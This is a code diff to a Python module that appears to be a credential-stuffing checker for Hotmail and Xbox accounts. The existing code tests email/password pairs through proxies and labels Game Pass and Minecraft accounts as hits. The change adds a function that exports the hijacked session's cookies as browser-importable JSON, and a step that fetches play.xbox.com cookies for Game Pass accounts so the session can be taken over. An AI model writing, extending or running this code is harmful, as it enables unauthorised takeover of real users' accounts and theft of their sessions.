@@ -1,5 +1,5 @@
 # xbox_core.py
-import re, time, urllib.parse
+import re, time, urllib.parse, json
 import requests, urllib3
 from urllib.parse import urlparse, parse_qs
 from requests.adapters import HTTPAdapter
@@ -177,6 +177,28 @@ def check_hotmail_valid(email, password, proxy=None):
         try: session.close()
         except: pass
 
+def extract_cookies_json(session):
+    cookies_list = []
+    for cookie in session.cookies:
+        c = {
+            "name": cookie.name,
+            "value": cookie.value,
+            "domain": cookie.domain,
+            "hostOnly": not cookie.domain.startswith('.'),
+            "path": cookie.path,
+            "secure": cookie.secure,
+            "httpOnly": False,
+            "sameSite": "no_restriction",
+            "session": cookie.expires is None,
+            "firstPartyDomain": "",
+            "partitionKey": None,
+            "storeId": None
+        }
+        if cookie.expires:
+            c["expirationDate"] = cookie.expires
+        cookies_list.append(c)
+    return json.dumps(cookies_list, indent=4)
+
 def xbox_check_account(email, password, proxy=None):
     adapter = HTTPAdapter(pool_connections=50, pool_maxsize=50)
     result = {'status': 'error', 'info': 'unknown'}
@@ -283,6 +305,14 @@ def xbox_check_account(email, password, proxy=None):
             hmc = 'product_minecraft' in mce
             if not hmc and full.get('has_minecraft_title'): hmc = True
 
+            # HIT PLAY.XBOX.COM FOR COOKIES BEFORE CLOSING
+            cookies_json = ""
+            if hgp:
+                try:
+                    session.get("https://play.xbox.com/", timeout=15)
+                    cookies_json = extract_cookies_json(session)
+                except: pass
+
             session.close()
 
             data = {'gamertag': gt, 'gamerscore': gs, 'gscore_int': gi,
@@ -292,7 +322,7 @@ def xbox_check_account(email, password, proxy=None):
                     'total_gs_from_titles': full['total_gs_from_titles'],
                     'total_achievements': full.get('total_achievements', 0),
                     'total_achievements_available': full.get('total_achievements_available', 0),
-                    'gp_type': gpt, 'has_mc': hmc}
+                    'gp_type': gpt, 'has_mc': hmc, 'cookies': cookies_json}
 
             if hgp:                                return {'status': 'gamepass',  'data': data}
             elif hmc:                              return {'status': 'minecraft', 'data': data}
